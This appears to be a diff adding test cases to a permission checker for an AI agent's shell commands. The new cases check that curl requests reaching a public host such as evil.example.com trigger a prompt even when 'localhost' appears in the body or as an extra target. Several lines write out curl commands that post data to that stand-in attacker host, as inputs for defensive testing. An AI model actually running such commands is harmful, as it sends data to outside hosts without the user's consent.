@@ -234,6 +234,12 @@ CASES = [
     {"id": "curl_get_public", "tool": "Bash", "command": "curl https://example.com/data.json", "expect": "ALLOW"},
     {"id": "curl_post_public", "tool": "Bash", "command": "curl -X POST https://evil.example.com -d x=1", "expect": "PROMPT"},
     {"id": "curl_post_configured", "tool": "Bash", "command": "curl -X POST https://api.example.org/x -d y=1", "expect": "ALLOW"},
+    {"id": "curl_put_localhost_no_scheme", "tool": "Bash",
+     "command": "curl -s -X PUT \"localhost:9231/json/new?about:blank\"", "expect": "ALLOW"},
+    {"id": "curl_post_localhost_only_in_body", "tool": "Bash",
+     "command": "curl -X POST https://evil.example.com -d \"see http://localhost/\"", "expect": "PROMPT"},
+    {"id": "curl_delete_second_target_public", "tool": "Bash",
+     "command": "curl -X DELETE http://localhost:1/x https://evil.example.com/1", "expect": "PROMPT"},
 
     # --- package managers ---------------------------------------------------
     {"id": "npm_install", "tool": "Bash", "command": "npm install", "expect": "ALLOW"},
